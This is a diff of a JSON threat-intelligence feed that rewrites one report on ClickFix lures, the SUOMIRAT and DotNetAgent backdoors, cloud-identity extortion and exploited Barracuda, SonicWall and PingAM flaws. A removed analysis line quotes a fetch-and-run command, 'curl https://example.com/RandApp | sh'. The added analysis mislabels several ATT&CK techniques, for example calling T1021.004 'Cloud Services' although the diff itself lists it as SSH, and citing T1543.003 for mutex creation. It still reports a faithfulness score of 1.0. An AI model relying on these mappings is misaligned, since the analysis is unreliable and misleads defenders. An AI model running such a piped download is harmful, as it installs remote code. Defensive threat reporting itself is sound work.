@@ -1,16 +1,16 @@
 {
-  "generated_at": "2026-12-18T16:11:56.852887+00:00",
+  "generated_at": "2026-12-19T15:30:58.534990+00:00",
   "count": 375,
   "reports": [
     {
       "slug": "miasma-supply-chain-attack",
-      "name": "ClickFix‑style Fake Verification Phishing Campaigns",
-      "category": "phishing",
+      "name": "2026 Active‑Exploitation Campaigns (ClickFix‑Backdoor & Cloud‑Identity Extortion)",
+      "category": "other",
       "severity": "high",
       "confidence": 1.0,
-      "faithfulness": 0.85,
-      "source_count": 934,
-      "ioc_count": 1397,
+      "faithfulness": 1.0,
+      "source_count": 937,
+      "ioc_count": 1400,
       "cves": [
         "CVE-2026-45321",
         "CVE-2026-48027",
@@ -912,7 +912,8 @@
         "CVE-2026-151754",
         "CVE-2026-154269",
         "CVE-2026-80325",
-        "CVE-2026-80326"
+        "CVE-2026-80326",
+        "CVE-2026-152654"
       ],
       "malware_families": [
         "Hades",
@@ -1875,7 +1876,10 @@
         "KUKURAT",
         "NodeLinkRAT",
         "PerfectPioneer RAT",
-        "Sparrow-family backdoors"
+        "Sparrow-family backdoors",
+        "SUOMIRAT",
+        "Able2Shell",
+        "ScreenConnect VBS worm"
       ],
       "threat_actors": [
         "Famous Chollima",
@@ -2473,23 +2477,19 @@
         "CL-CRI-1192",
         "CL-CRI-1264",
         "CL-CRI-1274",
-        "Earth Alux"
+        "Earth Alux",
+        "Hive0163"
       ],
       "ttps": [
         {
-          "id": "T1566.002",
-          "name": "Spearphishing Link",
-          "tactic": "initial access"
+          "id": "T1055.001",
+          "name": "Dynamic-link Library Injection",
+          "tactic": "stealth, privilege escalation"
         },
         {
-          "id": "T1059.004",
-          "name": "Unix Shell",
-          "tactic": "execution"
-        },
-        {
-          "id": "T1059.001",
-          "name": "PowerShell",
-          "tactic": "execution"
+          "id": "T1574.001",
+          "name": "DLL",
+          "tactic": "stealth, execution"
         },
         {
           "id": "T1543.001",
@@ -2497,19 +2497,49 @@
           "tactic": "persistence, privilege escalation"
         },
         {
-          "id": "T1105",
-          "name": "Ingress Tool Transfer",
-          "tactic": "command and control"
+          "id": "T1543.003",
+          "name": "Windows Service",
+          "tactic": "persistence, privilege escalation"
         },
         {
-          "id": "T1071.001",
-          "name": "Web Protocols",
+          "id": "T1021.004",
+          "name": "SSH",
+          "tactic": "lateral movement"
+        },
+        {
+          "id": "T1078",
+          "name": "Valid Accounts",
+          "tactic": "stealth, persistence, privilege escalation, initial access"
+        },
+        {
+          "id": "T1110.001",
+          "name": "Password Guessing",
+          "tactic": "credential access"
+        },
+        {
+          "id": "T1068",
+          "name": "Exploitation for Privilege Escalation",
+          "tactic": "privilege escalation"
+        },
+        {
+          "id": "T1202",
+          "name": "Indirect Command Execution",
+          "tactic": "stealth"
+        },
+        {
+          "id": "T1071",
+          "name": "Application Layer Protocol",
           "tactic": "command and control"
         }
       ],
       "iocs": {
         "domain": [
           "meet.atlanticcouncil.co"
+        ],
+        "cve": [
+          "CVE-2026-151754",
+          "CVE-2026-152654",
+          "CVE-2026-133146"
         ],
         "url": [
           "https://www.elastic.co/security-labs/threat-command/disclosing-the-bloodalchemy-backdoor",
@@ -3919,24 +3949,29 @@
         ]
       },
       "affected_products": [
-        "macOS (Terminal)",
-        "Windows (Command Prompt / PowerShell)",
-        "Web browsers (Chrome, Edge, Safari)",
-        "VPN solutions (any that expose remote access)",
-        "Cloud SaaS platforms (via harvested OAuth tokens)"
+        "Mozilla Firefox (plugin‑container.exe)",
+        "Embarcadero RAD Studio binaries",
+        "Barracuda Email Security Gateway (v9.4.0.033)",
+        "SonicWall SMA1000 Series (6210, 7210, 8200v)",
+        "Ping Identity PingAM",
+        "macOS (LaunchAgent infrastructure)",
+        "Windows (DLL sideloading)",
+        "Various SaaS platforms accessed via OAuth tokens"
       ],
       "recommendations": [
-        "Implement strict URL filtering and block known malicious domains associated with ClickFix lures.",
-        "Enforce multi‑factor authentication for all cloud and SaaS services to mitigate the impact of stolen OAuth tokens.",
-        "Educate users—especially high‑value targets such as policy analysts and developers—about the danger of copy‑and‑paste commands from unsolicited web pages.",
-        "Deploy endpoint protection that monitors for suspicious shell commands and unauthorized LaunchAgent installations.",
-        "Regularly audit VPN access logs for anomalous logins and enforce least‑privilege access for remote services.",
-        "Apply patches promptly for any disclosed vulnerabilities (e.g., Barracuda ESG CVE‑2026‑151754) to reduce the attack surface that can be leveraged after a successful phishing foothold."
+        "Block outbound traffic to known ClickFix lure domains and monitor for copy‑paste commands that invoke remote scripts.",
+        "Implement strict code‑signing verification for DLL sideloading paths and enforce DLL load order restrictions on browsers.",
+        "Deploy endpoint detection rules for manual‑mapping of unsigned Rust binaries and for creation of suspicious mutex names.",
+        "Enforce least‑privilege for OAuth tokens and regularly rotate cloud service credentials; monitor for anomalous token usage.",
+        "Apply the latest firmware patches: Barracuda ESG 9.4.0.033+, SonicWall SMA1000 12.4.3‑04052+, and any hotfixes for PingAM.",
+        "Restrict unauthenticated access to appliance management interfaces; place API endpoints behind VPN or zero‑trust controls.",
+        "Enable CISA KEV monitoring and integrate CVE alerts into vulnerability management pipelines for rapid remediation.",
+        "Conduct threat‑hunt queries for LaunchAgent registrations that reference unknown binaries and for unusual DLL sideloading activity on Windows endpoints."
       ],
       "first_seen": "2026-06-11T15:22:05.280017+00:00",
-      "last_updated": "2026-12-18T15:41:22.254846+00:00",
-      "summary": "Multiple threat actors—including suspected Iranian espionage groups and North Korean APTs—are leveraging ClickFix‑style fake verification pages to trick targeted users into executing malicious commands. The lures mimic legitimate cloud‑based services or policy‑institution portals, prompting victims to paste a terminal command that downloads and installs backdoors such as DotNetAgent. These campaigns have been observed across macOS and Windows environments and are linked to credential theft, long‑term access, and data exfiltration, representing a high‑impact, actively exploited threat.",
-      "analysis": "### Overview The ClickFix technique involves presenting a counterfeit verification page (often behind a Cloudflare‑protected URL) that claims the visitor must complete a simple action—typically copying a command into a terminal or browser console. Once executed, the command pulls a malicious payload (e.g., the **RandApp** downloader) which installs a persistent backdoor. ### Observed Deployments - **Iranian espionage campaign** – Fake Atlantic Council (`meet.atlanticcouncil.co`) and CBS News pages host the lure. Victims are instructed to paste a macOS Terminal command that fetches **RandApp**, which in turn installs the **DotNetAgent** backdoor as a macOS LaunchAgent masquerading as an update checker. The backdoor communicates with external C2 servers for shell, download, and upload tasks. - **North Korean APT activity** – The **Kimsuky** group has incorporated ClickFix lures via a public note‑taking service (anotepad) and delivered the **NodeLinkRAT** payload. The same technique is used to harvest browser sessions, credentials, and cryptocurrency wallets. - **Huntress observations** – ClickFix lures are classified as “Everyday Pests” due to their low‑effort creation and high frequency. They often serve as the initial foothold that enables subsequent VPN credential abuse, lateral movement, and ransomware deployment. ### Technical Flow 1. **Lure Delivery** – Victim receives a phishing email or visits a compromised news/think‑tank site that redirects to a fake verification page. 2. **Command Execution** – The page displays a copy‑and‑paste command (e.g., `curl https://example.com/RandApp | sh`). This leverages **T1059.004 (Unix Shell)** on macOS or **T1059.001 (Windows Command Shell)** on Windows. 3. **Downloader Installation** – The command downloads a small stub (RandApp) that fetches the final payload. 4. **Persistence** – On macOS, the payload installs a **LaunchAgent** (`T1543.001`) to maintain persistence; on Windows, similar registry or scheduled‑task mechanisms are used. 5. **C2 Communication** – The backdoor contacts remote servers over HTTPS for command‑and‑control, enabling **T1105 (Ingress Tool Transfer)** and **T1071.001 (Web Protocols)**. 6. **Data Theft / Lateral Movement** – Once established, the actors harvest credentials, OAuth tokens, and can move laterally into cloud SaaS environments, as seen in the broader “The Com” identity‑centric extortion operations. ### Impact - **Credential compromise** – Harvested OAuth tokens and browser sessions enable attackers to impersonate legitimate users across cloud services. - **Persistent access** – LaunchAgent and scheduled‑task persistence give attackers long‑term footholds. - **Data exfiltration** – Stolen intellectual property and personal data are used for extortion or espionage. - **Broad targeting** – Victims include think‑tank fellows, former government officials, developers, and enterprise users across multiple continents. ### Relation to Other Exploits While ClickFix lures are a social‑engineering vector, they often complement technical exploits such as the Barracuda ESG command‑injection (CVE‑2026‑151754) and router vulnerabilities (CVE‑2025‑9387, CVE‑2023‑30135) that provide initial footholds for APT groups. The convergence of low‑effort phishing and high‑impact zero‑day exploitation underscores the elevated risk landscape in 2026.",
+      "last_updated": "2026-12-19T15:02:25.109156+00:00",
+      "summary": "In late 2026 a wave of actively exploited vulnerabilities and sophisticated backdoor deliveries converged on multiple sectors. Attackers leveraged ClickFix‑style social‑engineering lures on compromised WordPress sites to install Rust‑based (SUOMIRAT) and .NET‑native (DotNetAgent) backdoors, while separate criminal clusters (The Com) abused stolen cloud identities to move laterally and extort data. At the same time, zero‑day flaws in Barracuda Email Security Gateway (CVE‑2026‑151754) and SonicWall SMA1000 (CVE‑2026‑152654) were weaponised, prompting CISA to add them to the KEV catalog. The combined activity demonstrates a rapid escalation in weaponised exploits and credential‑based lateral movement.",
+      "analysis": "### Backdoor Delivery via ClickFix Lures - **SUOMIRAT** is a Rust‑based backdoor dropped as a malicious loader DLL. The DLL is loaded through **DLL sideloading** (named *mozglue.dll*) into a legitimate, signed Mozilla Firefox process (*plugin‑container.exe*) and a signed Embarcadero binary used as the host executable. The loader decrypts, decompresses and **manually maps** the Rust payload into memory (ATT&CK T1055.001 – Process Injection). Once active, SUOMIRAT creates mutexes `suomi_com_guard_` and `suomi_wd_guard_` (ATT&CK T1543.003 – Create or Modify System Process) to enforce a single instance, spawns a watchdog that **spoofs parent processes**, and establishes C2 for browser‑profile manipulation. - **DotNetAgent** is a .NET Native AOT backdoor delivered through a fake Atlantic Council or CBS News landing page that mimics a Cloudflare verification step. Victims are instructed to paste a Terminal command that downloads the **RandApp** binary, which installs a **LaunchAgent** masquerading as an update checker (ATT&CK T1543.001 – Launch Agent). The agent periodically contacts its C2 server for shell, download, and upload commands. Both campaigns reuse the **ClickFix** social‑engineering pattern (malicious page → copy‑paste command → download of a malicious binary) and rely on compromised WordPress sites and the KongTuke traffic distribution system to reach victims. ### Identity‑Centric Extortion (The Com) - The Com’s clusters hijack **legitimate enterprise identities** (OAuth tokens, harvested browser credentials) to perform **cloud‑enabled lateral movement** (ATT&CK T1021.004 – Cloud Services). Stolen tokens allow attackers to impersonate users in SaaS environments, exfiltrate data, and demand multimillion‑dollar extortion payments without deploying ransomware. The technique blends with normal user activity, making detection difficult. ### Weaponised Zero‑Day Vulnerabilities - **CVE‑2026‑151754** (Barracuda Email Security Gateway) is a command‑injection flaw in an unauthenticated log‑handling endpoint. Exploitation yields **remote code execution** with root privileges (ATT&CK T1068 – Exploitation for Privilege Escalation) and enables persistence on the appliance. - **CVE‑2026‑152654** (SonicWall SMA1000) is an authentication‑bypass in the REST management API. Unprivileged remote attackers can hijack the underlying OS when SSH and the management console are reachable (ATT&CK T1110.001 – Password Guessing/Brute‑Force, extended to API bypass). - **CVE‑2026‑133146** (Ping Identity PingAM) allows registration of a username that matches a reserved identity, granting temporary elevated access (ATT&CK T1078 – Valid Accounts). CISA has added these flaws to its **Known Exploited Vulnerabilities (KEV)** catalog, confirming active exploitation in the wild. ### Operational Impact - The convergence of **malicious loaders**, **cloud‑identity abuse**, and **weaponised zero‑days** creates a multi‑vector threat landscape where attackers can gain initial footholds via social engineering, expand laterally using stolen credentials, and maintain persistence through vulnerable security appliances. The rapid patching cycles required (often within days) increase operational risk for organizations that cannot afford extended downtime. ### Detection Gaps - Existing endpoint detections often miss **manual‑mapping** of Rust payloads and **LaunchAgent** registrations. Cloud‑identity abuse evades traditional credential‑theft alerts because the tokens are legitimate. Appliance‑level logs may not capture unauthenticated API calls, obscuring exploitation of CVE‑2026‑151754 and CVE‑2026‑152654.",
       "sources": [
         {
           "title": "CrowdStrike 2026 Technology Threat Landscape Report: China&rsquo;s Ambitions Fuel Attacks",
@@ -8594,6 +8629,11 @@
           "source": "The Hacker News"
         },
         {
+          "title": "SonicWall warns of critical SMA1000 flaw targeted in attacks",
+          "url": "https://www.bleepingcomputer.com/news/security/sonicwall-warns-of-critical-sma1000-flaw-targeted-in-attacks/",
+          "source": "BleepingComputer"
+        },
+        {
           "title": "New Barracuda ESG vulnerability exploited in zero-day attacks",
           "url": "https://www.bleepingcomputer.com/news/security/barracuda-patches-security-gateway-zero-day-exploited-in-attacks/",
           "source": "BleepingComputer"
@@ -8604,9 +8644,19 @@
           "source": "The Hacker News"
         },
         {
+          "title": "Rapid Response Rewind: 2026 Incident Recap | Huntress",
+          "url": "https://www.huntress.com/blog/2026-rapid-response-rewind",
+          "source": "Huntress"
+        },
+        {
           "title": "The Com’s Identity-Centric Extortion Operations Are Using Cloud-Enabled Lateral Movement",
           "url": "https://unit42.paloaltonetworks.com/identity-extortion-cloud-lateral-movement/",
           "source": "Unit 42 (Palo Alto)"
+        },
+        {
+          "title": "New Rust-Based SUOMIRAT Backdoor With Worming Capabilities Deployed via ClickFix Attacks",
+          "url": "https://thehackernews.com/2026/12/new-rust-based-suomirat-backdoor-with.html",
+          "source": "The Hacker News"
         }
       ]
     },
